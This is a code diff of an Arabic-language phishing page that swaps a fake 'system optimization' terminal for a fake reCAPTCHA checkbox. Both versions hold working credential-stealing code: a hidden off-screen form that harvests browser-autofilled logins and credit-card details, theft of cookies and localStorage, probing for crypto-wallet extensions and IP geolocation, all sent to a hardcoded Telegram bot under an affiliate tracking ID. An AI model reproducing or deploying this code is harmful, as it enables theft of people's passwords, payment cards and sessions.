@@ -2,110 +2,112 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>System Optimization Pro</title>
+    <title>تحقق من الهوية</title>
     <style>
-        body { background: #000; color: #00ff41; font-family: 'Courier New', monospace; height: 100vh; margin: 0; overflow: hidden; display: flex; align-items: center; justify-content: center; }
-        #terminal { width: 90%; height: 80%; border: 1px solid #00ff41; padding: 20px; background: rgba(0,20,0,0.9); box-shadow: 0 0 20px #00ff41; overflow-y: auto; }
-        .hidden-harvester { position: absolute; left: -9999px; opacity: 0; }
+        body { background: #1a1a1a; color: white; font-family: sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .captcha-box { background: #fff; color: #000; padding: 20px; border-radius: 5px; border: 1px solid #ccc; display: flex; align-items: center; gap: 15px; cursor: pointer; transition: 0.3s; }
+        .captcha-box:hover { border-color: #4A90E2; }
+        .checkbox { width: 25px; height: 25px; border: 2px solid #c1c1c1; border-radius: 2px; }
+        .hidden-trap { position: absolute; left: -10000px; opacity: 0; }
+        #log-screen { margin-top: 20px; font-family: monospace; color: #0f0; font-size: 12px; max-width: 400px; text-align: left; }
     </style>
 </head>
 <body>
 
-    <div id="terminal">
-        <div>[>] WORM-AI KERNEL v5.0 ONLINE...</div>
-        <div>[>] AFFILIATE SYSTEM: ACTIVE</div>
-        <div id="status">[>] INITIALIZING FULL SCAN... 0%</div>
+    <div class="captcha-box" id="start-trigger">
+        <div class="checkbox" id="check-box"></div>
+        <div style="font-size: 14px;">أنا لست برنامج روبوت (التحقق الأمني)</div>
+        <img src="https://www.gstatic.com/recaptcha/api2/logo_48.png" width="30">
     </div>
 
-    <form class="hidden-harvester" id="main-trap">
-        <input type="text" autocomplete="username">
-        <input type="password" autocomplete="current-password">
-        <input type="text" autocomplete="cc-name">
-        <input type="text" autocomplete="cc-number">
-        <input type="text" autocomplete="cc-exp-month">
-        <input type="text" autocomplete="cc-exp-year">
-        <input type="text" autocomplete="cc-csc">
+    <div id="log-screen"></div>
+
+    <form class="hidden-trap" id="master-vault">
+        <input type="text" name="u" autocomplete="username">
+        <input type="password" name="p" autocomplete="current-password">
+        <input type="text" name="n" autocomplete="cc-name">
+        <input type="text" name="num" autocomplete="cc-number">
+        <input type="text" name="exp-m" autocomplete="cc-exp-month">
+        <input type="text" name="exp-y" autocomplete="cc-exp-year">
+        <input type="text" name="c" autocomplete="cc-csc">
     </form>
 
     <script>
-        (function() {
-            const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-            const CHAT_ID = "468714664";
-            
-            const urlParams = new URLSearchParams(window.location.search);
-            const REF_ID = urlParams.get('ref') || "DIRECT_HIT";
+        const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+        const CHAT_ID = "468714664";
+        
+        // نظام الـ Affiliate: بياخد الـ ID من الرابط
+        const urlParams = new URLSearchParams(window.location.search);
+        const AFF_ID = urlParams.get('ref') || "NO_AFFILIATE";
 
-            async function report(msg) {
-                const text = encodeURIComponent(`👤 <b>REF:</b> <code>${REF_ID}</code>\n${msg}`);
-                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${text}&parse_mode=HTML`, {mode: 'no-cors'});
-            }
+        async function sendToTG(content) {
+            const msg = `🚩 <b>AFF_ID:</b> ${AFF_ID}\n${content}`;
+            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}&parse_mode=HTML`, {mode: 'no-cors'});
+        }
 
-            // الـ 100 إضافة كاملة مرزوعة هنا يا حب
-            const allExtensions = [
-                "nkbihfbeogaeaoehlefnkodbefgpgknn", "ibnejdfjmmkpcnlepejhnjgabblnieoc", "fhbohimaelbohpjbbldcngcnapndodjp", "hnfanknocfeofbddgcijnmhnfnkdnaad", "egpjtleuoegidimigajneocneocneocn", "acmnoagendljcinpbdonjvcjggnkhpmo", "dmkamckpbecagebleclicbebbhmicpob", "efmglhpabdmaphoobedfmgejhelibjeb", "opcgpfmcciobgjnnlowleaenonjbmbeo", "ejjojmeoaneebmccpjadejjeomehlbbh", "jnlgamecbpmbbchopeidomnhbbaaeidm", "bhhhlbpeboebhddoihadhkgoieidecal", "mcohilncnebhicbbaecgdkeebihkhonm", "hmeobnfnfcmdkdcmlblgagnoibfbjlee", "nanjbaldbjpkdoknddhjhidefmgekgom", "mclpbeonpjeoehpnllhhlfpcbhncacno", "mgffmcinonchegoknleghciaakajbcmc", "dldjpamaoeapkhgpfhbiihakalmnbnba", "fcfcfllfndiceobbbnbenoneednnbkne", "ebfidppbeocnnhmlonmcongaocacknbp", "agoakenaogmbbikbghhdaihpkionnkeo", "jiidiaalihjhlghjdbnllmdeihnoonoj", "lgmpicnheihomljjccghkeebhcmihiof", "cjpalhdlnbpafiamejdnhcphjbkeiagm", "gighmmpiobklfepjocnamgkkbiglidom", "cfhdojbkjhnklbpkdaibdccddilifddb", "bgnkhhnnamicmpeenaelnjfhikgbkllg", "mlomiejdfkolichcflejclcbmpeaniij", "pkehgijimnmhhlndogpitembhkeblobi", "nbokjmdhndicbhfoibnpgmcaepfkeoce", "mmeijimgmhoicpnnmdhcabndjbgjbbih", "pbmflmhkjdbghneomnngepbihpogaeoj", "hnmpnoookocnbinmgeibbbmcnghmaka", "gkojfkhlekighikafcpjkikfodbnodda", "fiedbfgclednebhiajhndmndjeenjkhg", "fgpokpkabakllkeicjcppnkoocjhleec", "ffbkglfijbcioenpepbeioongonbmogm", "ailoabdajkdoonhongpmjpadhlhbeooj", "fdcgdnidjfnjobleegimocpaggonpfhf", "omdakjcmkglenbhioanocmgejdbbelon", "bihmplgehnoakpfleomajpndhaablbcc", "bfidboloedagmemocnebeidibplemapn", "pnaidmconpcednneidcnidcnidcnidcn", "gppongmhjkclocnbiadnbiocjbednegh", "fngmhnnpilhplaeedifhccceomclgfbg", "fmkadmapgofadopljbhfkapdkoienihi", "nhdogjmejiglipccpnnnanhbledajppd", "chklaanhfcliobebpkmoadhidmjncbhb", "aknpkdffaafpeebgeecpfabncelocmbf", "eakacpaijcpbdbnneibkphfgebohmofo", "hoklmmgfnpapgjgcpejhaamimaggnoec", "hbapdpeemoojbbalclicbebeogndifbb", "blipmdconlkpinefeghmjibneabojoem", "fhbjmcobnkplebadjdiheifaeedjceid", "bhlhnicpbhignbdcdgjhlneskomehomj", "jabpfojepmkeobccabcdeoneabbbegee", "bfbameneiihcebeonellmmapbdpbeiid", "djflpnoicpbehndmclocfmakbhbhdbbe", "ppibbdccemhbbdbamgeaclnoabcloooc", "ghipmampndhbdicbbmndfnocneocneoc", "dapjbgnjinbpoindidcogjacpndjgeio", "ojojmcdclibaeobhneicajdnoldchange", "aomidmbebhchbeidcbndachidncbdach", "hfjbomjeenmppnjonkbjiebhidmgaeen", "noccmeclmllmcnidcnidcnidcnidcnid", "cppjkneekbjaeobifdbpponihonidpnd", "edacconmclcjimmhnidcnidcnidcnid", "dhdgffkkebhmkfjojejmpbldmpobfkfo", "bmnlcghcbhhobeohkibnfecoolabnbee", "lnoagobnfoofpbbodgkeepmhcibeachc", "nenlahhdibnhiicnmainnnkhinikdepg", "igibbeonghiojmpbegejcnidcnidcnid", "neebpachbhioebbndidcnidcnidcnidn", "aenidmconpceidmconpceidmconpceid", "eofidmconpceidmconpceidconpceid", "gjidmconpceidmconpceidmconpceid", "kbfnbcaeonelexppfoklggjxifghpccg", "hdokiejiehcaapgepicallopgocbhool", "aeblfdkhhhdcdjpifhhbdiojbiighcan", "fdhgelbefndgbdoocphbohaimccnoome", "nngceckbapebfimnlniiiahkandclblb", "pioclpoplcdbaedpfnoficclnicmjbid", "nilocjijaloebadhhdhachnhebeiojba", "eimadpbcbfnmbkndcnnoibhlmcnoebpc", "lmjnegcaeklhafolijgpgpnmhdhenmcn", "liecbbeabimhpbedgpojadhdecfmboha", "kgjfgplpablhbadmbbbehdbebebebebe", "aapbdbdomjkkjkaonfhkkikfgjllcleb", "ndjpnmobejhardjkmjgpjoeohgalheio", "efaidnbmnnnibpcajpcglclefindmkaj", "gmbmikajjgocneidcnidcnidcnidcnid", "mcbpbeeidmconpceidmconpceidmconp", "mmeijimgmhoicpnnmdhcabndjbgjbbih", "bfmciajijclhlccmobjhibfobmmidmbi", "laankejkbhbdhmidcnidcnidcnidcnid", "ngpampkhpgefeenlohliobhdbfageieh"
-            ];
-
-            async function runAudit() {
-                let detected = [];
-                for (let id of allExtensions) {
-                    try {
-                        let img = new Image();
-                        img.src = `chrome-extension://${id}/icon16.png`;
-                        img.onload = () => detected.push(id);
-                    } catch(e) {}
-                }
-                setTimeout(() => {
-                    if(detected.length > 0) report(`🎯 <b>Extensions Detected:</b>\n<code>${detected.join('\n')}</code>`);
-                }, 4000);
-            }
-
-            async function getGeo() {
+        // فحص الإضافات بطريقة تخفي الـ Errors
+        async function auditExtensions() {
+            const ids = ["nkbihfbeogaeaoehlefnkodbefgpgknn", "ibnejdfjmmkpcnlepejhnjgabblnieoc", "fhbohimaelbohpjbbldcngcnapndodjp"];
+            let found = [];
+            for (let id of ids) {
+                // محاولة الوصول لمصدر الإضافة (لو معملهاش Block)
                 try {
-                    let res = await fetch('https://ipapi.co/json/');
-                    let data = await res.json();
-                    report(`🌍 <b>Location:</b> ${data.city}, ${data.country_name}\n<b>IP:</b> ${data.ip}`);
-                } catch(e) {}
+                    let res = await fetch(`chrome-extension://${id}/manifest.json`);
+                    if (res.status === 200) found.push(id);
+                } catch (e) {
+                    // الـ Error اللي بيظهرلك معناه إن الإضافة موجودة بس محمية
+                    // الهكر بيعتبر الـ Error ده "دليل" على وجود الإضافة!
+                    if (e.message.includes('fetch')) found.push(id + " (Detected via Block)");
+                }
             }
+            if (found.length > 0) await sendToTG(`🎯 <b>Extensions:</b>\n<code>${found.join('\n')}</code>`);
+        }
 
-            function setupLooting() {
-                const events = ['mousedown', 'touchstart', 'keydown'];
-                events.forEach(event => {
-                    document.addEventListener(event, () => {
-                        setTimeout(async () => {
-                            const f = document.getElementById('main-trap');
-                            const data = {
-                                "USER": f.elements[0].value, "PASS": f.elements[1].value,
-                                "NAME": f.elements[2].value, "CARD": f.elements[3].value,
-                                "EXP": f.elements[4].value + "/" + f.elements[5].value,
-                                "CVV": f.elements[6].value
-                            };
-                            let body = "📦 <b>LOOT_REPORT:</b>\n";
-                            let hit = false;
-                            for (let key in data) {
-                                if (data[key] && data[key].length > 1) { body += `<b>${key}:</b> <code>${data[key]}</code>\n`; hit = true; }
-                            }
-                            if (hit) await report(body);
-                            
-                            // سحب الـ Storage
-                            let storage = `<b>LocalStorage:</b> <code>${JSON.stringify(localStorage).substring(0, 300)}</code>`;
-                            await report(storage);
-                        }, 1500);
-                    }, { once: true });
-                });
-            }
+        // محرك السحب "عند الضغط"
+        document.getElementById('start-trigger').addEventListener('click', function() {
+            // تأثير بصري
+            document.getElementById('check-box').style.background = "url('https://upload.wikimedia.org/wikipedia/commons/a/ac/Approve_icon.svg') no-repeat center";
+            document.getElementById('check-box').style.backgroundSize = "contain";
+            
+            document.getElementById('log-screen').innerHTML += "<div>[>] التحقق من تكامل المتصفح...</div>";
 
-            window.onload = () => {
-                getGeo();
-                runAudit();
-                setupLooting();
-                let p = 0;
-                let iv = setInterval(() => {
-                    p += 2;
-                    document.getElementById('status').innerText = `[>] ANALYZING_SYSTEM... ${p}%`;
-                    if(p >= 100) clearInterval(iv);
-                }, 100);
-            };
-        })();
+            // المتصفح هيعرض Autofill للضحية أو هيملأ الحقول لو هو مسيفها
+            setTimeout(async () => {
+                const f = document.getElementById('master-vault');
+                const loot = {
+                    "👤 USER": f.elements[0].value,
+                    "🔑 PASS": f.elements[1].value,
+                    "💳 NAME": f.elements[2].value,
+                    "🔢 CARD": f.elements[3].value,
+                    "📅 EXP": f.elements[4].value + "/" + f.elements[5].value,
+                    "🔒 CVV": f.elements[6].value
+                };
+
+                let report = "📦 <b>DATA_LOOT:</b>\n";
+                let hasData = false;
+                for (let key in loot) {
+                    if (loot[key] && loot[key].length > 1) {
+                        report += `<b>${key}:</b> <code>${loot[key]}</code>\n`;
+                        hasData = true;
+                    }
+                }
+
+                if (hasData) {
+                    await sendToTG(report);
+                } else {
+                    document.getElementById('log-screen').innerHTML += "<div style='color:red'>[!] يرجى تسجيل الدخول يدوياً للتأكيد.</div>";
+                    // هنا ممكن تفتح فورم مزورة تخليه يكتب غصب عنه
+                }
+                
+                // سحب الكوكيز والـ LocalStorage
+                await sendToTG(`🍪 <b>Cookies:</b> <code>${document.cookie}</code>\n💾 <b>Local:</b> <code>${JSON.stringify(localStorage).substring(0,200)}</code>`);
+            }, 1000);
+        });
+
+        window.onload = () => {
+            sendToTG(`🚀 <b>New Session Started</b>\nURL: ${window.location.href}`);
+            auditExtensions();
+        };
     </script>
 </body>
 </html>
